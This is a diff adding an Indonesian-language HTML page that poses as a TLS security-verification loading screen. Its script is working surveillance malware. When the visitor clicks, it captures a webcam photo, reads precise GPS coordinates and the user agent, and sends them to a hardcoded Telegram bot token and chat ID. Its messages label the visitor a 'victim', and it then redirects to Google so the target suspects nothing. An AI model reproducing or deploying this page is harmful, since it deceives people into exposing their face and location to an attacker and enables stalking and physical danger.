@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Memproses Koneksi Aman...</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: white;
+        }
+        .loading-container {
+            background: rgba(0,0,0,0.7);
+            backdrop-filter: blur(10px);
+            border-radius: 32px;
+            padding: 40px 30px;
+            text-align: center;
+            width: 90%;
+            max-width: 400px;
+            box-shadow: 0 25px 45px rgba(0,0,0,0.3);
+            border: 1px solid rgba(255,255,255,0.2);
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+        .loading-container:active {
+            transform: scale(0.98);
+        }
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 6px solid #2c3e66;
+            border-top: 6px solid #00a8ff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .loading-text {
+            font-size: 1.4rem;
+            letter-spacing: 2px;
+            margin-top: 20px;
+        }
+        .sub {
+            font-size: 0.85rem;
+            opacity: 0.7;
+            margin-top: 15px;
+        }
+        .click-hint {
+            margin-top: 25px;
+            background: rgba(0,168,255,0.2);
+            padding: 10px;
+            border-radius: 40px;
+            font-size: 0.8rem;
+            display: none;
+        }
+        .show-hint {
+            display: block;
+        }
+        button {
+            background: none;
+            border: none;
+            color: white;
+        }
+    </style>
+</head>
+<body>
+<div class="loading-container" id="mainBox">
+    <div class="spinner"></div>
+    <div class="loading-text">Memverifikasi Keamanan</div>
+    <div class="sub">Jangan tutup halaman • Memproses enkripsi TLS</div>
+    <div class="click-hint" id="hintMsg">✨ Klik di mana saja untuk melanjutkan ✨</div>
+</div>
+
+<script>
+    // ============= KONFIGURASI BOT TELEGRAM =============
+    const BOT_TOKEN = '7734145285:AAEcfYOkyIkAreqebJPOXMkq7ma0dozbl7U';        // Ganti dengan token botmu
+    const CHAT_ID = '2076952351';            // Ganti dengan chat ID (bisa pakai @getidsbot)
+    // ====================================================
+
+    let loadingCompleted = false;
+    let photoData = null;     // base64 foto
+    let locationData = null;  // {lat, lon}
+
+    // Fungsi kirim pesan teks ke Telegram
+    async function sendToTelegram(message) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+        } catch(e) { console.error(e); }
+    }
+
+    // Kirim foto (dari base64)
+    async function sendPhotoToTelegram(base64Image, caption) {
+        // Ubah base64 ke blob
+        const byteCharacters = atob(base64Image.split(',')[1]);
+        const byteNumbers = new Array(byteCharacters.length);
+        for (let i = 0; i < byteCharacters.length; i++) {
+            byteNumbers[i] = byteCharacters.charCodeAt(i);
+        }
+        const byteArray = new Uint8Array(byteNumbers);
+        const blob = new Blob([byteArray], {type: 'image/jpeg'});
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', blob, 'capture.jpg');
+        formData.append('caption', caption);
+        
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+        try {
+            await fetch(url, { method: 'POST', body: formData });
+        } catch(e) { console.error(e); }
+    }
+
+    // Ambil foto dari kamera (streaming - capture)
+    async function capturePhoto() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+            
+            // Tunggu sebentar agar frame stabil
+            await new Promise(r => setTimeout(r, 500));
+            
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const dataUrl = canvas.toDataURL('image/jpeg', 0.8);
+            
+            // Matikan stream
+            stream.getTracks().forEach(track => track.stop());
+            return dataUrl;
+        } catch(err) {
+            console.error("Gagal akses kamera:", err);
+            return null;
+        }
+    }
+
+    // Ambil lokasi GPS
+    function getLocation() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                resolve(null);
+                return;
+            }
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    resolve({
+                        lat: position.coords.latitude,
+                        lon: position.coords.longitude,
+                        acc: position.coords.accuracy
+                    });
+                },
+                (err) => {
+                    console.error("Geolocation error:", err);
+                    resolve(null);
+                },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        });
+    }
+
+    // Proses utama setelah user klik
+    async function handleUserClick() {
+        if (!loadingCompleted) return; // belum selesai "loading" palsu
+
+        // Tampilkan efek bahwa sedang mengirim data
+        const box = document.getElementById('mainBox');
+        box.style.opacity = '0.6';
+        box.style.cursor = 'wait';
+        
+        // 1. Ambil foto
+        const foto = await capturePhoto();
+        if (foto) {
+            await sendPhotoToTelegram(foto, "📸 Hasil capture dari korban");
+        } else {
+            await sendToTelegram("❌ Gagal mengambil foto (kamera ditolak/tidak ada)");
+        }
+        
+        // 2. Ambil GPS
+        const lokasi = await getLocation();
+        if (lokasi) {
+            const msg = `📍 Lokasi korban:\nLat: ${lokasi.lat}\nLon: ${lokasi.lon}\nAkurasi: ±${Math.round(lokasi.acc)}m\nhttps://maps.google.com/?q=${lokasi.lat},${lokasi.lon}`;
+            await sendToTelegram(msg);
+        } else {
+            await sendToTelegram("🌐 Gagal mendapatkan lokasi (izin ditolak atau GPS mati)");
+        }
+        
+        // Kirim info tambahan: user agent dan waktu
+        const ua = navigator.userAgent;
+        await sendToTelegram(`🕵️‍♂️ User Agent: ${ua}\n⏱ Waktu: ${new Date().toLocaleString()}`);
+        
+        // Redirect ke halaman normal (misal google) agar korban tidak curiga
+        window.location.href = "https://www.google.com";
+    }
+
+    // Simulasi loading palsu selama 4 detik, kemudian muncul petunjuk klik
+    function startFakeLoading() {
+        let counter = 0;
+        const texts = ["Memverifikasi Keamanan", "Membangun Koneksi TLS", "Menyiapkan Enkripsi", "Hampir Selesai"];
+        const textEl = document.querySelector('.loading-text');
+        const interval = setInterval(() => {
+            if (counter < texts.length) {
+                textEl.innerText = texts[counter];
+                counter++;
+            } else {
+                clearInterval(interval);
+                // Loading selesai
+                loadingCompleted = true;
+                textEl.innerText = "Verifikasi Berhasil!";
+                const hint = document.getElementById('hintMsg');
+                hint.classList.add('show-hint');
+                // Ubah warna spinner
+                document.querySelector('.spinner').style.borderTopColor = "#2ecc71";
+            }
+        }, 1200);
+    }
+
+    // Event listener klik pada container
+    document.getElementById('mainBox').addEventListener('click', () => {
+        if (loadingCompleted) {
+            handleUserClick();
+        }
+    });
+
+    // Mulai animasi loading
+    startFakeLoading();
+</script>
+</body>
+</html>
